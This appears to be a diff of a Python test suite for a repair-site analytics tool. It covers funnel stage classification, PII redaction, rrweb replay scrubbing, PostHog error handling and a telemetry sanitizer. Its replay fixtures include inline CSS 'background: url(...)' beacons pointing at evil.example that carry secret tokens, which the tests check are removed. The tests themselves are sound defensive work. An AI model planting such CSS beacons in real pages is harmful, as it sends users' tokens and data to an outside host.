@@ -171,18 +171,20 @@ class TestFunnelClassification(unittest.TestCase):
         self.assertEqual(res["reached_stages"], ["device", "model", "fault"])
 
     def test_price_drop_off_requires_price_visible_signal(self):
-        # wizard_step: resolution and contact/dismiss wizard_resolution do NOT overcount price views
+        # wizard_step: resolution and wizard_resolution (before postcode/service reveal) stay at fault
         non_price = drs.classify_funnel_progress([
             {"event": "wizard_step", "step": "resolution"},
+            {"event": "wizard_resolution", "properties": {"route": "repair"}},
+            {"event": "wizard_resolution", "properties": {"route": "diagnostic"}},
             {"event": "wizard_resolution", "properties": {"route": "contact"}},
-            {"event": "wizard_resolution", "properties": {"route": "dismiss"}},
+            {"event": "wizard_postcode_entered"},
         ])
         self.assertEqual(non_price["max_step"], "fault")
         self.assertNotIn("price", non_price["reached_stages"])
 
         res = drs.classify_funnel_progress([
             {"event": "wizard_resolution", "properties": {"route": "repair"}},
-            {"event": "wizard_out_of_area"},
+            {"event": "wizard_courier_quoted"},
         ])
         self.assertEqual(res["max_step"], "price")
         self.assertEqual(res["drop_off_step"], "price")
@@ -318,6 +320,8 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
         self.assertNotIn("\u2013", clean)
         self.assertNotIn("test@example.com", clean)
         self.assertEqual(drs.sanitise_plain_english("Device->Model"), "Device to Model")
+        self.assertEqual(drs.sanitise_plain_english("Device\u2013>Model"), "Device to Model")
+        self.assertEqual(drs.sanitise_plain_english("Device\u2014>Model"), "Device to Model")
 
     def test_redact_payload_recursively_scrubs_nested_strings(self):
         nested = {
@@ -369,8 +373,8 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
                                 "tagName": "input",
                                 "attributes": {
                                     "id": "customer-jane-example",
-                                    "class": "qw-input customer-jane-example",
-                                    "style": "background: url(https://evil.example/track?token=CSS_SECRET_TOKEN); color: red;",
+                                    "class": "qw-input qw-jane-smith customer-jane-example",
+                                    "style": 'background: url(https://evil.example/track?token=CSS_SECRET_TOKEN); content: "Jane Smith"; color: red;',
                                     "value": "Jane Example",
                                     "placeholder": "Call 07700 900123",
                                     "data-customer": "Jane Example",
@@ -419,7 +423,7 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
                                 "type": 2,
                                 "id": 7,
                                 "tagName": "style",
-                                "childNodes": [{"type": 3, "id": 8, "textContent": ".btn { color: #000; background: url('https://evil.example/bg?token=STYLE_TOKEN'); }", "isStyle": True}],
+                                "childNodes": [{"type": 3, "id": 8, "textContent": '.btn { color: #000; content: "Jane Smith"; background: url(\'https://evil.example/bg?token=STYLE_TOKEN\'); }', "isStyle": True}],
                             },
                         ],
                     },
@@ -448,7 +452,8 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
         scrubbed = drs.scrub_rrweb_events(raw_events)
         blob = json.dumps(scrubbed)
         for leak in (
-            "secretpass", "user:", "Jane Example", "jane-example", "Alistair", "Vance", "Jos", "Garc", "Østergaard", "Åsa",
+            "secretpass", "user:", "Jane Example", "jane-example", "Jane Smith", "qw-jane-smith",
+            "Alistair", "Vance", "Jos", "Garc", "Østergaard", "Åsa",
             "CSS_SECRET_TOKEN", "STYLE_TOKEN", "data-customer", "aria-description", "evil.example", "07700900123",
             "12 Baker Street", "42 High Road",
             "alice", "bob@example.com", "carol@example.com", "07700 900123", "7946", "W1W 7BE", "%40",
@@ -538,6 +543,15 @@ class TestSafeErrorHandlingAndTransportFailures(unittest.TestCase):
             with self.assertRaises(RuntimeError) as ctx:
                 client.fetch_session_blob_keys("abc")
         self.assertEqual(str(ctx.exception), "PostHog replay request failed (transport_error)")
+
+        # Later blob range 404 preserves earlier range data and flags partial=True
+        ev_line = json.dumps(["win-1", {"type": 4, "timestamp": 1000, "data": {"width": 390, "height": 844}}]).encode("utf-8")
+        keys_16 = [str(i) for i in range(16)]
+        with mock.patch.object(client, "fetch_session_blob_keys", return_value=keys_16):
+            with mock.patch.object(client, "get_bytes", side_effect=[ev_line, err_404]):
+                events, stats = client.fetch_session_rrweb_events("abc", max_blobs=24)
+        self.assertEqual(len(events), 1)
+        self.assertTrue(stats["partial"])
 
     def test_slack_transport_error_falls_through_to_next_token_without_leaking_secrets(self):
         creds = {
@@ -1007,28 +1021,31 @@ console.log(JSON.stringify({ captured, regOnce, reg, after1Pct, unobs1Pct, after
         out = json.loads(proc.stdout)
         serialised = json.dumps(out)
 
-        # Zero PII, names, emails, unapproved external hosts, credentials, or arbitrary unsafe strings
+        # Zero PII, names, emails, shared device/session IDs, unapproved external hosts, credentials, or arbitrary strings
         for forbidden in (
             "alice", "example.com", "customer-private.example", "jane-example", "jane example",
             "jane", "07700900123", "7946", "john-smith", "user:pass", "secret_note",
+            "0194b1d2-3456-7890-abcd-ef1234567890",
         ):
             self.assertNotIn(forbidden, serialised.lower())
 
-        # Fail-closed CRO sanitizer preserves valid UUID & SDK token & whatsapp:[redacted], drops phone $device_id
-        # & synthetic name in label, strips $user_id/$session_entry_url/$set/$set_once, and fails closed on error
+        # Fail-closed CRO sanitizer isolates telemetry with ephemeral cro-* ID & $process_person_profile=false,
+        # preserves SDK token & whatsapp:[redacted], drops shared $device_id/$session_id & synthetic label, and fails closed
         cro_ev = out["cleanedIdentifiedCro"]
-        self.assertEqual(cro_ev["distinct_id"], "0194b1d2-3456-7890-abcd-ef1234567890")
+        self.assertTrue(cro_ev["distinct_id"].startswith("cro-"))
+        self.assertEqual(cro_ev["properties"]["distinct_id"], cro_ev["distinct_id"])
+        self.assertFalse(cro_ev["properties"]["$process_person_profile"])
         self.assertEqual(cro_ev["properties"]["token"], "phc_TestProjectToken123456")
         self.assertEqual(cro_ev["properties"]["$referrer"], "https://[external]")
+        self.assertNotIn("$device_id", cro_ev["properties"])
         self.assertNotIn("$session_id", cro_ev["properties"])
         self.assertNotIn("label", cro_ev["properties"])
         self.assertNotIn("$set", cro_ev)
         self.assertNotIn("$set_once", cro_ev)
         self.assertNotIn("$user_id", cro_ev["properties"])
         self.assertNotIn("$session_entry_url", cro_ev["properties"])
-        self.assertEqual(cro_ev["properties"]["distinct_id"], "0194b1d2-3456-7890-abcd-ef1234567890")
         self.assertEqual(cro_ev["properties"]["template_variant"], "ico-11")
-        self.assertEqual(out["cleanedPhoneDeviceIdCro"]["distinct_id"], "anon_cro")
+        self.assertTrue(out["cleanedPhoneDeviceIdCro"]["distinct_id"].startswith("cro-"))
         self.assertNotIn("$device_id", out["cleanedPhoneDeviceIdCro"]["properties"])
         self.assertEqual(out["cleanedWhatsappCta"]["properties"]["href"], "whatsapp:[redacted]")
         self.assertEqual(out["cleanedWhatsappCta"]["properties"]["label"], "whatsapp_link")
